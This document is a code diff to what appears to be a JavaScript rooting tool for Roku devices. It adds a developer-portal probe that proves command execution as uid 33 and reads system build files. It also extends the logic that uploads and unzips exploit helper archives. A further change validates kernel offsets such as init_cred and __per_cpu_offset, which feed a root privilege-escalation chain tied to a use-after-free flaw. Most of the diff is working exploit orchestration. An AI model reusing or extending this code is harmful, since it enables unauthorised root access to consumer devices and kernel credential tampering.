@@ -22,6 +22,7 @@ import { buildMultipart } from './multipart.js';
 import { t } from './i18n.js';
 import { matchTargets, modelMatchesTarget, targetModelIds } from './kernels.js';
 import { targetEnvFromTarget, isHex32 } from './payload.js';
+import { evaluateMethodRouting, deviceOsVersion } from './method_routing.js';
 
 export const DCL_MAX_SUFFIX = 117;
 export const DCL_PLACEHOLDER_SIZE = 4 * 1024 * 1024;
@@ -314,18 +315,21 @@ export function matchRoku161Device(meta, kernelsDoc) {
   for (const target of candidates) {
     if (target.hidden !== true || target.experimental !== true || target.unofficial !== true) { reasons.push('target_flags'); continue; }
     const summary = meta || {};
-    const osVersion = String(summary.osVersion || summary.os || '');
+    const osVersion = String(summary.osVersion || summary.os || summary.softwareVersion || '');
     const swBuild = String(summary.softwareBuild || '');
     const buildNumber = String(summary.buildNumber || summary.buildInfo || '');
-    if (osVersion && osVersion !== '16.1.4') { reasons.push('os'); continue; }
-    if (swBuild && swBuild !== '1227') { reasons.push('software_build'); continue; }
+    const osm = /^(\d+\.\d+\.\d+)(?:\.(\d+))?/.exec(String(target.os || ''));
+    const targetBase = osm ? osm[1] : '';
+    const targetCode = osm && osm[2] ? osm[2] : '';
+    if (osVersion && targetBase && !(osVersion === targetBase || osVersion.startsWith(targetBase + '.'))) { reasons.push('os'); continue; }
+    if (swBuild && targetCode && swBuild !== targetCode) { reasons.push('software_build'); continue; }
     if (!buildNumber || !(buildNumber === target.build || buildNumber.startsWith(target.build + '_'))) { reasons.push('build'); continue; }
     if (summary.kernel && !String(summary.kernel).includes(target.kernel)) { reasons.push('kernel'); continue; }
     if (summary.arch && !/arm/i.test(String(summary.arch))) { reasons.push('arch'); continue; }
     if (!modelMatchesTarget(summary, target, { fullBuildMatch: true })) { reasons.push('model'); continue; }
     const fullMeta = {
       kernel: summary.kernel || target.kernel, arch: summary.arch || target.arch,
-      os: osVersion || '16.1.4', softwareBuild: swBuild || '1227',
+      os: osVersion || targetBase, softwareBuild: swBuild || targetCode,
       buildInfo: buildNumber, buildNumber,
       model: summary.model || '', hw: summary.hw || summary.hardware || '',
       modelNumber: summary.modelNumber || summary.model_number || '',
@@ -341,11 +345,120 @@ export function matchRoku161Device(meta, kernelsDoc) {
   return { ok: false, target: null, reason: [...new Set(reasons)].join(',') || 'no_match' };
 }
 
+/**
+ * Generic method routing for a device (pure): 16.1+ auto-selects portal,
+ * pre-16.1 offers both; strict GhostLock root only when the validated target
+ * gate matches. Portal generic probe is allowed on any device with dev portal.
+ */
+export function evaluatePortalRouting(meta, kernelsDoc) {
+  const m = meta || {};
+  const doc = kernelsDoc || { targets: [] };
+  const gate = matchRoku161Device(m, doc);
+  let effective = m;
+  if (!deviceOsVersion(effective) && gate.ok && gate.target) {
+    effective = { ...effective, softwareVersion: String(gate.target.os || '').split('.').slice(0, 3).join('.') };
+  }
+  if (!deviceOsVersion(effective)) {
+    const build = String(m.buildNumber || m.buildInfo || m.build || '');
+    if (build) {
+      const bt = (doc.targets || []).find((x) => x && x.parsejson_uaf === 'patched' && x.build && (build === x.build || build.startsWith(x.build + '_') || build.includes(x.build)));
+      if (bt) effective = { ...effective, softwareVersion: String(bt.os || '').split('.').slice(0, 3).join('.') };
+    }
+  }
+  const routing = evaluateMethodRouting(effective, {
+    portalRootValidated: gate.ok,
+    portalRootTargetId: gate.target?.id || null,
+    portalRootReason: gate.reason || '',
+  });
+  return { ...routing, target: gate.target || null, gate };
+}
+
+/** Fixed read-only-ish diagnostic commands for the generic uid-33 portal probe. */
+export const PORTAL_PROBE_COMMANDS = [
+  { id: 'id', command: 'busybox id' },
+  { id: 'pwd', command: 'busybox pwd' },
+  { id: 'uname', command: 'busybox uname -a' },
+  { id: 'incoming', command: 'busybox ls -la /incoming' },
+  { id: 'build', command: 'busybox cat /etc/build-info' },
+];
+
+/**
+ * Generic dev-portal DCL probe on any Roku with dev mode/portal access:
+ * proves uid 33 command execution and collects basic diagnostics. NEVER
+ * uploads/runs root_orch3 or any target-specific GhostLock helper/offset.
+ */
+export async function runPortalDclProbe(transport, {
+  host, portalPort = 80, username = 'rokudev', password = '',
+  onLog = defaultLogger, onStage = () => {}, signal = null, commands = PORTAL_PROBE_COMMANDS,
+} = {}) {
+  const logs = [];
+  const t0 = nowMs();
+  const log = (msg, level = 'info') => { const e = { t: nowMs() - t0, level, msg }; logs.push(e); try { onLog(msg, level, e); } catch { /* ignore */ } };
+  const stage = (s) => { try { onStage(s); } catch { /* ignore */ } };
+  const result = { ok: false, authenticated: false, uid33: false, uid: '', outputs: [], commands: [], logs, error: '' };
+  try {
+    if (!host) throw new Error(t('portalErrNoHost'));
+    const pass = password == null ? '' : String(password);
+    if (!pass) throw new Error(t('digestPassRequired'));
+    const list = Array.isArray(commands) && commands.length ? commands : PORTAL_PROBE_COMMANDS;
+    const session = new PortalDclSession(transport, { host, portalPort, username, password: pass, onLog: log, signal });
+    stage('auth');
+    log(t('r161LogPortalAuth'), 'dim');
+    await session.ensureChallenge();
+    result.authenticated = true;
+    log(t('r161LogProbeStart'), 'info');
+    stage('probe');
+    for (const item of list) {
+      if (signal && signal.aborted) throw Object.assign(new Error(t('portalErrCancelled')), { cancelled: true });
+      const id = String(item.id || item.command || '?');
+      const command = String(item.command || '');
+      let output = '';
+      let ok = false;
+      try {
+        const r = await runDclCommand(session, command, { onLog: log, convertTimeoutMs: 10000, convertRetries: 2, outRetries: 3 });
+        output = String(r.output || '').trim();
+        ok = true;
+      } catch (e) {
+        output = `ERRO: ${e.message || String(e)}`;
+      }
+      result.commands.push({ id, command, ok, output });
+      log(t('r161LogProbeCmd', { cmd: command, out: output.slice(0, 240) || '—' }), ok ? 'dim' : 'warn');
+      if (id === 'id' || /busybox\s+id\b/.test(command)) {
+        result.uid33 = /uid=33\b/.test(output) || /www-data/.test(output);
+        const m = /uid=(\d+)/.exec(output);
+        if (m) result.uid = m[1];
+      }
+    }
+    result.outputs = result.commands.map((x) => ({ id: x.id, output: x.output }));
+    result.ok = result.authenticated && result.commands.some((x) => x.id === 'id' && x.ok);
+    if (result.ok && result.uid33) log(t('r161LogProbeOk'), 'ok');
+    else if (result.ok) log(t('r161LogProbeDone'), 'warn');
+    else throw new Error(t('r161ErrProbeFailed'));
+    stage('done');
+    return result;
+  } catch (e) {
+    result.error = e.message || String(e);
+    log(t('r161LogProbeFail', { err: result.error }), 'error');
+    return result;
+  }
+}
+
 export function roku161RootArgs(target) {
   const rc = target?.root_chain;
   const off = target?.offsets || {};
   if (!rc || !off) throw new Error(t('r161ErrTargetInvalid', { reason: 'root_chain/offsets' }));
   if (!Number.isInteger(rc.root_port) || rc.root_port < 1024 || rc.root_port > 65535) throw new Error(t('r161ErrTargetInvalid', { reason: 'root_chain/root_port' }));
+  const parseU32 = (value, name) => {
+    const s = String(value ?? '').trim();
+    if (!/^0x[0-9a-fA-F]{1,8}$/.test(s)) throw new Error(t('r161ErrTargetInvalid', { reason: `root_chain/${name}` }));
+    return parseInt(s, 16) >>> 0;
+  };
+  const pcpuAddr = parseU32(off.__per_cpu_offset, '__per_cpu_offset');
+  if (pcpuAddr < 0xc0000004) throw new Error(t('r161ErrTargetInvalid', { reason: 'root_chain/__per_cpu_offset' }));
+  const rqCurr = parseInt(String(off.rq_curr ?? '0x4a8'), 16);
+  if (!Number.isFinite(rqCurr) || rqCurr < 0x40 || rqCurr > 0x10000 || (rqCurr & 3)) {
+    throw new Error(t('r161ErrTargetInvalid', { reason: 'root_chain/rq_curr' }));
+  }
   return [
     hexArg(off.init_nsproxy, 'init_nsproxy'),
     hexArg(off.init_cred, 'init_cred'),
@@ -353,6 +466,9 @@ export function roku161RootArgs(target) {
     hexArg(rc.init_uts_ns, 'init_uts_ns'),
     hexArg(off.panic_on_oops, 'panic_on_oops'),
     hexArg(rc.v_rq, 'v_rq'),
+    hexArg(off.runqueues, 'runqueues'),
+    '0x' + ((pcpuAddr - 4) >>> 0).toString(16),
+    '0x' + (rqCurr >>> 0).toString(16),
   ];
 }
 
@@ -450,6 +566,7 @@ export async function runRoku161PortalRoot(transport, {
     log(t('r161LogUploadHelper', { size: formatBytes(zip.length) }), 'info');
     await uploadDclArchive(session, zip, tag, { onLog: log, retries: uploadRetries, timeoutMs: 30000 });
     log(t('r161LogExtract'), 'info');
+    await runDclCommand(session, 'busybox mkdir -p /incoming/w', { onLog: log, convertTimeoutMs: 8000, convertRetries: 2 });
     const unzip = await runDclCommand(session, `busybox unzip -o /incoming/devlib_${tag}.zip -d /incoming/w`, { onLog: log, convertTimeoutMs: 12000, convertRetries: 2 });
     if (!/inflating:\s+p\b/i.test(unzip.output) || !/inflating:\s+r\b/i.test(unzip.output)) {
       throw new Error(t('r161ErrExtract', { out: unzip.output.slice(0, 200) || '?' }));
@@ -571,6 +688,7 @@ export async function runRoku161ManagerHandoff(transport, {
     await session.ensureChallenge();
     await uploadDclArchive(session, zip, tag, { onLog: log, retries: 4, timeoutMs: 45000 });
     log(t('r161LogHandoffExtract', { size: formatBytes(zip.length) }), 'info');
+    await runDclCommand(session, 'busybox mkdir -p /incoming/m', { onLog: log, convertTimeoutMs: 8000, convertRetries: 2 });
     const ex = await runDclCommand(session, `busybox unzip -o /incoming/devlib_${tag}.zip -d /incoming/m`, { onLog: log, convertTimeoutMs: 20000, convertRetries: 2 });
     if (!/handoff\.marker/i.test(ex.output) || !/miragemd/i.test(ex.output)) {
       throw new Error(t('r161ErrExtract', { out: ex.output.slice(0, 200) || '?' }));
